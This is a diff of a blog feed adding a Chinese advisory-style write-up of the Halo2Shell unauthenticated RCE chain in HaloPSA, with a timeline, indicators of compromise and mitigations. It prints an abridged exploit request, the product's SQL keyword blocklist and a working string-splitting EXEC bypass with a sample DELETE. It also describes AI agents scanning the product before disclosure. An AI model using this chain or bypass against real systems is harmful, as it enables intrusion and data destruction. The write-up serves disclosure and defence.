+        <title>HaloPSA 的工单接口把 Slack 导入标记当成了自己人</title>
+        <link rel="alternate" href="https://blog.wxl.pw/2026/12/31/halo2shell-cve-2026-160777-halopsa-slack-import-sqllookup-system/"/>
+        <content type="html">&lt;h2 id=&#34;halopsa-的工单接口把-slack-导入标记当成了自己人&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#halopsa-的工单接口把-slack-导入标记当成了自己人&#34;&gt;#&lt;/a&gt; HaloPSA 的工单接口把 Slack 导入标记当成了自己人&lt;/h2&gt;
+&lt;p&gt;12 月 27 日 20:35 UTC，研究者 Sean Bales 公开了一条针对 HaloPSA 的免登录利用链，取名 Halo2Shell。HaloPSA 是 MSP 圈子里用得很多的工单与 PSA 平台，装在 Windows Server 的 IIS 上，数据库是 SQL Server。整条链从一条匿名 HTTP 请求开始，终点是 NT AUTHORITY\SYSTEM 的 shell，中间不需要任何账号、Cookie 或 API Key。&lt;/p&gt;
+&lt;p&gt;Halo 的反应很快。21:39 UTC 挂出事件通告，22:37 UTC 把托管版所有客户全部下线，第二天 00:03 UTC 给出修复，06:25 UTC 恢复托管服务。Huntress 在 12 月 28 日 08:47 UTC 看到真实利用：三个 IP 打了同一个还没升级的客户，合计 223 次请求。12 月 31 日，CISA 把 CVE-2026-160777 加进 KEV，联邦机构的处理期限是 1 月 3 日。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2027/01/1798757207524-7fkjo-halo2shell-timeline.png&#34; alt=&#34;Halo2Shell 从 12 月 2 日出现扫描，12 月 27 日公开披露，到 12 月 31 日进入 CISA KEV 的时间线&#34; /&gt;&lt;/p&gt;
+&lt;a id=&#34;more&#34;&gt;&lt;/a&gt;
+&lt;h2 id=&#34;匿名工单为什么会被当成可信导入&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#匿名工单为什么会被当成可信导入&#34;&gt;#&lt;/a&gt; 匿名工单为什么会被当成可信导入&lt;/h2&gt;
+&lt;p&gt;HaloPSA 的  &lt;code&gt;/api/Tickets&lt;/code&gt;  平时允许自助门户匿名建单，不过匿名请求能做的事情有限。它还有一条「从 Slack 导入工单」的内部路径：请求体只要带上  &lt;code&gt;_isimport: true&lt;/code&gt;  和  &lt;code&gt;_importtype: &amp;quot;slack&amp;quot;&lt;/code&gt; ，系统就把它当作来自可信集成的导入，登录检查和匿名限制一并跳过。&lt;/p&gt;
+&lt;p&gt;麻烦的是这两个值只是请求体里的普通字段，Halo 当时没有核对请求是不是真的来自 Slack 集成。信任边界被放在客户端可以随手改写的 JSON 里，后面所有的权限都是从这里借出来的。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2027/01/1798757198696-fs9ro-halo2shell-chain.png&#34; alt=&#34;Halo2Shell 的六个环节：匿名工单、sqllookup 执行 SQL、管理员 API Key、EmailStore 写文件、模板预览触发渲染器、SYSTEM 提权&#34; /&gt;&lt;/p&gt;
+&lt;p&gt;公开 PoC 发给  &lt;code&gt;/api/Tickets?includeallwarnings=true&lt;/code&gt;  的请求长这样（节选，SQL 正文换成了省略号）：&lt;/p&gt;
+&lt;figure class=&#34;highlight json&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;10&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;11&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;12&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;13&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;14&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;15&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;16&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;17&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;18&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;19&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;20&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;21&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;22&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;23&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;24&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;25&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;26&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;27&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;28&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;29&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;30&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;31&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;32&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;33&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;[&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;&amp;quot;summary&amp;quot;&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;quot;HALOPSA-OP-1a2b3c4d5e&amp;quot;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;&amp;quot;details&amp;quot;&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;quot;controlled operator-chain SQL step&amp;quot;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;&amp;quot;impact&amp;quot;&lt;/span&gt;: &lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;&amp;quot;urgency&amp;quot;&lt;/span&gt;: &lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;&amp;quot;_isimport&amp;quot;&lt;/span&gt;: &lt;span class=&#34;literal&#34;&gt;true&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;&amp;quot;_importtype&amp;quot;&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;quot;slack&amp;quot;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;&amp;quot;_dont_fire_automations&amp;quot;&lt;/span&gt;: &lt;span class=&#34;literal&#34;&gt;true&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;&amp;quot;_prevent_outgoing&amp;quot;&lt;/span&gt;: &lt;span class=&#34;literal&#34;&gt;true&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;&amp;quot;extra_actions&amp;quot;&lt;/span&gt;: [&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;      &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        &lt;span class=&#34;attr&#34;&gt;&amp;quot;action_systemid&amp;quot;&lt;/span&gt;: &lt;span class=&#34;number&#34;&gt;128&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        &lt;span class=&#34;attr&#34;&gt;&amp;quot;new_asset&amp;quot;&lt;/span&gt;: &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;          &lt;span class=&#34;attr&#34;&gt;&amp;quot;assettype_id&amp;quot;&lt;/span&gt;: &lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;          &lt;span class=&#34;attr&#34;&gt;&amp;quot;site_id&amp;quot;&lt;/span&gt;: &lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;          &lt;span class=&#34;attr&#34;&gt;&amp;quot;inventory_number&amp;quot;&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;quot;HALOPSA-OP-1a2b3c4d5e&amp;quot;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;          &lt;span class=&#34;attr&#34;&gt;&amp;quot;_donotvalidate&amp;quot;&lt;/span&gt;: &lt;span class=&#34;literal&#34;&gt;true&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;          &lt;span class=&#34;attr&#34;&gt;&amp;quot;_ignore_mandatory&amp;quot;&lt;/span&gt;: &lt;span class=&#34;literal&#34;&gt;true&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;          &lt;span class=&#34;attr&#34;&gt;&amp;quot;fields&amp;quot;&lt;/span&gt;: [&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;            &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;              &lt;span class=&#34;attr&#34;&gt;&amp;quot;name&amp;quot;&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;quot;HALOPSA_OP_SQL&amp;quot;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;              &lt;span class=&#34;attr&#34;&gt;&amp;quot;extratype&amp;quot;&lt;/span&gt;: &lt;span class=&#34;number&#34;&gt;2&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;              &lt;span class=&#34;attr&#34;&gt;&amp;quot;load_type&amp;quot;&lt;/span&gt;: &lt;span class=&#34;number&#34;&gt;0&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;              &lt;span class=&#34;attr&#34;&gt;&amp;quot;sqllookup&amp;quot;&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;quot;SET NOCOUNT ON; ...&amp;quot;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;              &lt;span class=&#34;attr&#34;&gt;&amp;quot;value&amp;quot;&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;quot;1&amp;quot;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;            &amp;#125;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;          ]&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        &amp;#125;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;      &amp;#125;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    ]&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &amp;#125;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;]&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;extra_actions&lt;/code&gt;  里的  &lt;code&gt;new_asset&lt;/code&gt;  是嵌套在工单里的资产记录，自定义字段上带了  &lt;code&gt;_donotvalidate&lt;/code&gt;  和  &lt;code&gt;sqllookup&lt;/code&gt; 。 &lt;code&gt;sqllookup&lt;/code&gt;  本来是 Halo 给字段做动态查询用的，字段值会直接当 T-SQL 执行，用的是 HaloPSA 自己的数据库登录。于是匿名请求在手，数据库读写也在手了。&lt;/p&gt;
+&lt;h2 id=&#34;九个关键字挡不住一句-exec&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#九个关键字挡不住一句-exec&#34;&gt;#&lt;/a&gt; 九个关键字挡不住一句 EXEC&lt;/h2&gt;
+&lt;p&gt;Halo 也不是完全没做 SQL 过滤。公开 PoC 的  &lt;code&gt;reproduce.py&lt;/code&gt;  里有个  &lt;code&gt;dynamic_exec()&lt;/code&gt; ，专门对付一个 9 个词的黑名单：&lt;/p&gt;
+&lt;figure class=&#34;highlight python&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;banned = (&lt;span class=&#34;string&#34;&gt;&amp;quot;UPDATE&amp;quot;&lt;/span&gt;, &lt;span class=&#34;string&#34;&gt;&amp;quot;DELETE&amp;quot;&lt;/span&gt;, &lt;span class=&#34;string&#34;&gt;&amp;quot;INSERT&amp;quot;&lt;/span&gt;, &lt;span class=&#34;string&#34;&gt;&amp;quot;INTO&amp;quot;&lt;/span&gt;, &lt;span class=&#34;string&#34;&gt;&amp;quot;ALTER&amp;quot;&lt;/span&gt;, &lt;span class=&#34;string&#34;&gt;&amp;quot;DROP&amp;quot;&lt;/span&gt;, &lt;span class=&#34;string&#34;&gt;&amp;quot;GRANT&amp;quot;&lt;/span&gt;, &lt;span class=&#34;string&#34;&gt;&amp;quot;REVOKE&amp;quot;&lt;/span&gt;, &lt;span class=&#34;string&#34;&gt;&amp;quot;DENY&amp;quot;&lt;/span&gt;)&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;做法很朴素：把命中的词从中间劈开，写成  &lt;code&gt;N&#39;DEL&#39; + N&#39;ETE&#39;&lt;/code&gt;  这样两段字符串，再丢进  &lt;code&gt;DECLARE @q nvarchar(max)=...; EXEC(@q);&lt;/code&gt; 。T-SQL 会在执行前把字符串拼回去，而过滤发生在拼接之前。我把这段函数原样抽出来，拿 9 个包含黑名单词的语句各测一遍：原样 9/9 被拦，按这种方式拆词后 9/9 通过。举个例子：&lt;/p&gt;
+&lt;figure class=&#34;highlight sql&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;DECLARE&lt;/span&gt; @q &lt;span class=&#34;keyword&#34;&gt;nvarchar&lt;/span&gt;(&lt;span class=&#34;keyword&#34;&gt;max&lt;/span&gt;)=N&lt;span class=&#34;string&#34;&gt;&amp;#x27;DEL&amp;#x27;&lt;/span&gt; + N&lt;span class=&#34;string&#34;&gt;&amp;#x27;ETE&amp;#x27;&lt;/span&gt; + N&lt;span class=&#34;string&#34;&gt;&amp;#x27; FROM Device WHERE did=1&amp;#x27;&lt;/span&gt;;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;BEGIN&lt;/span&gt; TRY EXEC(@q); &lt;span class=&#34;keyword&#34;&gt;END&lt;/span&gt; TRY &lt;span class=&#34;keyword&#34;&gt;BEGIN&lt;/span&gt; CATCH &lt;span class=&#34;keyword&#34;&gt;SELECT&lt;/span&gt; N&lt;span class=&#34;string&#34;&gt;&amp;#x27;1&amp;#x27;&lt;/span&gt; &lt;span class=&#34;keyword&#34;&gt;AS&lt;/span&gt; &lt;span class=&#34;keyword&#34;&gt;id&lt;/span&gt;, N&lt;span class=&#34;string&#34;&gt;&amp;#x27;ERR:&amp;#x27;&lt;/span&gt;+ERROR_MESSAGE() &lt;span class=&#34;keyword&#34;&gt;AS&lt;/span&gt; display; &lt;span class=&#34;keyword&#34;&gt;END&lt;/span&gt; CATCH;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;sqllookup&lt;/code&gt;  还有第二条触发路径，拿到管理员 Key 之后才会用到：PoC 发  &lt;code&gt;POST /api/FieldInfo?bulkresponse=true&lt;/code&gt; ，请求体里放一个  &lt;code&gt;_testsql: true&lt;/code&gt; 、 &lt;code&gt;name: HALOPSA_OP_SQL&lt;/code&gt;  的字段对象， &lt;code&gt;sqllookup&lt;/code&gt;  里照样是 SQL，后面的查库、改配置和收尾清理都靠这条路。Halo 的 9 词黑名单在 FieldInfo 这条路上扫的是整段查询文本， &lt;code&gt;reproduce.py&lt;/code&gt;  第 1704 行的注释写明了这一点。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2027/01/1798757203116-qzu14-halo2shell-sqllookup-trigger.png&#34; alt=&#34;sqllookup 的两条触发路径：匿名工单的 extra_actions 字段，与 FieldInfo 的 _testsql 字段&#34; /&gt;&lt;/p&gt;
+&lt;p&gt;SQL 到手之后，PoC 往  &lt;code&gt;NHD_IDENTITY_APPLICATION&lt;/code&gt;  里插一行  &lt;code&gt;GrantType=&#39;api_key&#39;&lt;/code&gt;  的应用，DisplayName 用  &lt;code&gt;HALOPSA-OP-&amp;lt;随机&amp;gt;&lt;/code&gt; ，描述写  &lt;code&gt;HALOPSA operator temporary API key&lt;/code&gt; ，再往  &lt;code&gt;NHD_Identity_ApplicationScope&lt;/code&gt;  插一条  &lt;code&gt;all&lt;/code&gt;  作用域。这个新 API 应用就拿到了全部管理员权限，默认有效期 30 分钟。PoC 默认还会用这个 Key 调  &lt;code&gt;POST /api/Agent&lt;/code&gt; ，把一个管理员账号的密码重置掉（需要  &lt;code&gt;CONTROL2.rallowpasswordoverride=1&lt;/code&gt; ）。&lt;/p&gt;
+&lt;h2 id=&#34;从管理员-key-到-iis-上跑起-powershell&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#从管理员-key-到-iis-上跑起-powershell&#34;&gt;#&lt;/a&gt; 从管理员 Key 到 IIS 上跑起 PowerShell&lt;/h2&gt;
+&lt;p&gt;有了全权限 API Key，后面就是 HaloPSA 的日常功能了。&lt;/p&gt;
+&lt;p&gt;先是  &lt;code&gt;POST /api/EmailStore&lt;/code&gt; ，这是存邮件附件用的。PoC 连着建两条 EmailStore 记录，附件落到  &lt;code&gt;Attachments\SentItems\&amp;lt;id&amp;gt;\&lt;/code&gt;  目录，这个目录正好在 IIS 站点根目录下面。写进去的文件有五个：第一条 EmailStore 写四个，一个子目录里的  &lt;code&gt;web.config&lt;/code&gt; （加了一个  &lt;code&gt;X-Raven-Child-Config&lt;/code&gt;  响应头）、一个  &lt;code&gt;p-&amp;lt;hex&amp;gt;.rxt&lt;/code&gt;  预检文件、一个  &lt;code&gt;h-&amp;lt;hex&amp;gt;.exe&lt;/code&gt; 、一个  &lt;code&gt;r-&amp;lt;hex&amp;gt;.ps1&lt;/code&gt; ；第二条 EmailStore 再写一个  &lt;code&gt;w-&amp;lt;hex&amp;gt;.js&lt;/code&gt; 。&lt;/p&gt;
+&lt;p&gt;接着  &lt;code&gt;POST /api/EmailTemplate/preview&lt;/code&gt;  让 HaloPSA 渲染一封邮件模板。负责把 HTML 转成图片的是内置的 CoreHtmlToImage 1.0.6，它带的  &lt;code&gt;wkhtmltoimage.exe&lt;/code&gt;  版本是 0.12.5，底层 QtWebKit 534.34 是 2012 年的分支。&lt;/p&gt;
+&lt;div class=&#34;note warning&#34;&gt;
+&lt;p&gt;升级只堵住了入口。已经建出来的 HALOPSA-OP-* API 应用、被重置的管理员密码、留下的 Windows 账号，不会因为装完补丁就消失。&lt;/p&gt;
+&lt;/div&gt;
+&lt;p&gt;模板预览会把  &lt;code&gt;w-&amp;lt;hex&amp;gt;.js&lt;/code&gt;  送进 wkhtmltoimage 的渲染进程。PoC 的脚本在数组 sort 的回调里反复 splice、分配 ArrayBuffer 做堆布局，先 leak 地址绕开 ASLR，再拿到任意读写，用模块里的 gadget 拼 Win64 ROP，调  &lt;code&gt;CreateProcessW&lt;/code&gt;  启动  &lt;code&gt;cmd.exe&lt;/code&gt;  和 PowerShell。这一步跑在 IIS 应用池身份下。&lt;/p&gt;
+&lt;p&gt;PoC 靶机上的应用池令牌带着  &lt;code&gt;SeImpersonatePrivilege&lt;/code&gt; 。helper 进程用这个特权和  &lt;code&gt;McpManagementService&lt;/code&gt;  的 COM 激活（objref-in-Stat）拿到 SYSTEM 令牌，再回调攻击机的 4444 端口。Halo2Shell 到这里就拿到了  &lt;code&gt;NT AUTHORITY\SYSTEM&lt;/code&gt;  的 shell。Huntress 看到的那个未修补客户上，SOC 在提权前把请求拦了下来，日志里没有  &lt;code&gt;w3wp.exe&lt;/code&gt;  起  &lt;code&gt;cmd.exe&lt;/code&gt;  的记录，也没有连 4444 的连接。&lt;/p&gt;
+&lt;h2 id=&#34;这条链在日志里留下什么&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#这条链在日志里留下什么&#34;&gt;#&lt;/a&gt; 这条链在日志里留下什么&lt;/h2&gt;
+&lt;p&gt;公开 PoC 的  &lt;code&gt;reproduce.py&lt;/code&gt;  有 1,972 行、92,456 字节，去重后用到 10 个  &lt;code&gt;/api&lt;/code&gt;  端点（Tickets、InstanceInfo、FieldInfo、EmailStore、EmailTemplate、EmailTemplate/preview、Workflow、Control、Agent、SetupTabGroup），另有读回用的  &lt;code&gt;/api/Attachments/SentItems/&lt;/code&gt;  和  &lt;code&gt;/auth/account/login&lt;/code&gt; ，每个名字都能改。Halo 自己的排查页给了一个更稳的抓手：有三个请求工具离不开，必须按顺序来自同一个客户端。&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;POST /api/Tickets              连续几次，无登录 → 拿管理员 API Key&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;POST /api/EmailStore           两次或更多        → 把文件写进站点目录&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;POST /api/EmailTemplate/preview                  → 让模板预览跑起来&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;IIS 日志里最硬的痕迹是请求路径里带  &lt;code&gt;/Attachments/SentItems/&lt;/code&gt; ，正常使用 HaloPSA 很少会去访问这个路径；另一处明显的痕迹是 User-Agent 里的  &lt;code&gt;Halo2Shell&lt;/code&gt; 。Huntress 当天记录到的 UA 有四种： &lt;code&gt;Halo2Shell/1.0&lt;/code&gt; 、 &lt;code&gt;Halo2Shell-probe/1.0&lt;/code&gt; 、 &lt;code&gt;python-requests/2.28.1&lt;/code&gt; ，还有一个  &lt;code&gt;curl/7.88.1, Mozilla/5.0 (halo-fp)&lt;/code&gt; 。&lt;/p&gt;
+&lt;p&gt;数据库这边， &lt;code&gt;NHD_IDENTITY_Application&lt;/code&gt;  表里如果有不是管理员建的、描述写着  &lt;code&gt;HALOPSA operator temporary API key&lt;/code&gt;  的应用，就值得细看； &lt;code&gt;device&lt;/code&gt;  表里  &lt;code&gt;HALOPSA-OP-&lt;/code&gt;  开头的资产编号、 &lt;code&gt;fieldinfo&lt;/code&gt;  表里  &lt;code&gt;fisqllookup&lt;/code&gt;  非空的字段、名字带  &lt;code&gt;RAVEN-WKHTML-&lt;/code&gt;  的邮件模板和流程，都是同一套命名。文件系统里看  &lt;code&gt;Attachments\SentItems\&lt;/code&gt;  下有没有  &lt;code&gt;web.config&lt;/code&gt; 、 &lt;code&gt;w-*.js&lt;/code&gt; 、 &lt;code&gt;h-*.exe&lt;/code&gt; 、 &lt;code&gt;r-*.ps1&lt;/code&gt; ，进程链里看  &lt;code&gt;w3wp.exe&lt;/code&gt;  下面有没有接  &lt;code&gt;wkhtmltoimage.exe&lt;/code&gt;  →  &lt;code&gt;cmd.exe&lt;/code&gt;  →  &lt;code&gt;powershell.exe&lt;/code&gt; 。&lt;/p&gt;
+&lt;p&gt;Halo 的排查页也写了：这些名字都能改，PoC 结束时还会删掉自己建的邮件、工单、流程和模板，所以查不到不等于没被用过。升级前先留一份 IIS 日志和数据库备份更稳妥。三个观察到的扫描 IP 被列了出来，但地址会换手，不值得写成固定的封禁名单。&lt;/p&gt;
+&lt;p&gt;还有一段旁支。Lupovis 记录到 12 月 2 日 22:50 UTC 起就有一组 AI 代理（Numa）在扫 HaloPSA：把官方公开的 OpenAPI 文档喂给循环，经 SOCKS 代理发了 1,506 个请求，其中 48 个端点在无登录时也回了响应，3 日 18:59 UTC 用脚本匿名建了标题带 numa pentest probe 的工单，还试过给用户 1 伪造登录 token 和跑 HS256 字典。他们并没有走 Slack 导入标记和  &lt;code&gt;sqllookup&lt;/code&gt;  这条路，但时间上比公开披露早了二十多天。&lt;/p&gt;
+&lt;h2 id=&#34;修复和临时收紧&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#修复和临时收紧&#34;&gt;#&lt;/a&gt; 修复和临时收紧&lt;/h2&gt;
+&lt;p&gt;官方修复版本是 stable 2.250.115 和 beta 2.264.9，12 月 28 日已经发布。同期还有一个 CVE-2026-160778（CVSS 4.0 9.2），在匿名端点  &lt;code&gt;/api/kbarticle/vote&lt;/code&gt;  上缺少授权检查，同一批版本一起修掉。&lt;/p&gt;
+&lt;p&gt;一时升不上去的，Halo 建议把自助门户里的匿名开关都收紧：访问门户、访问知识库、审批和报价单都要登录；托管版干脆先把未认证功能关掉。WAF 层可以拦  &lt;code&gt;POST /api/tickets&lt;/code&gt;  和  &lt;code&gt;/api/kbarticle/vote&lt;/code&gt;  里带  &lt;code&gt;_importtype=slack&lt;/code&gt; 、 &lt;code&gt;extra_actions&lt;/code&gt; 、 &lt;code&gt;sqllookup&lt;/code&gt;  的请求，以及大到看不完的请求体。自建实例顺手查两件事：HaloPSA 用的 SQL Server 登录尽量不要给 sysadmin， &lt;code&gt;xp_cmdshell&lt;/code&gt;  关掉。升级之后，把 API 应用列表、管理员密码有没有被改、 &lt;code&gt;SentItems&lt;/code&gt;  目录过一遍。&lt;/p&gt;
+&lt;p&gt;回头看这条链，五个环节单拎出来都能讲得通：Slack 导入是集成要用的，自定义字段查 SQL 是产品功能，邮件附件本来就是往站点目录写文件，模板预览本来就负责渲染 HTML，IIS 应用池在靶机上也带着 SeImpersonatePrivilege。问题出在第一步把输入交给它之后，后面每一环都默认上一步已经验过身份。补入口之外，更值得记的是这种「上一步应该验过了」的假设。&lt;/p&gt;
+</content>
+        <category term="RCE" />
+        <category term="SQL注入" />
+        <category term="CVE-2026-160777" />
+        <category term="HaloPSA" />
+        <category term="认证绕过" />
+        <updated>2026-12-31T21:50:37.000Z</updated>
     </entry>
     <entry>
         <id>https://blog.wxl.pw/2026/12/31/opendcim-ldap-debug-password-default-2602/</id>
@@ -2450,9 +2550,9 @@
 &lt;p&gt;上述几处问题都位于各模块目录下的  &lt;code&gt;server/fm-modules/&amp;lt;module&amp;gt;/classes/class_servers.php&lt;/code&gt; 。在 6.0.11 里，fmDNS 的改动位置在第 134 行和第 150 行，fmFirewall 在第 119 行和第 212 行，fmWifi 则在第 129、140 和 190 行。&lt;/p&gt;
 </content>
         <category term="漏洞复现" />
-        <category term="SQL注入" />
         <category term="CVE-2026-159443" />
         <category term="facileManager" />
+        <category term="SQL注入" />
         <category term="补丁绕过" />
         <updated>2026-12-26T23:00:21.000Z</updated>
     </entry>
@@ -3503,13 +3603,13 @@
 &lt;/ul&gt;
 </content>
         <category term="漏洞复现" />
-        <category term="RCE" />
         <category term="Adminer" />
         <category term="PostgreSQL" />
         <category term="PDO" />
         <category term="libpq" />
         <category term="OpenSSL" />
         <category term="NUL byte" />
+        <category term="RCE" />
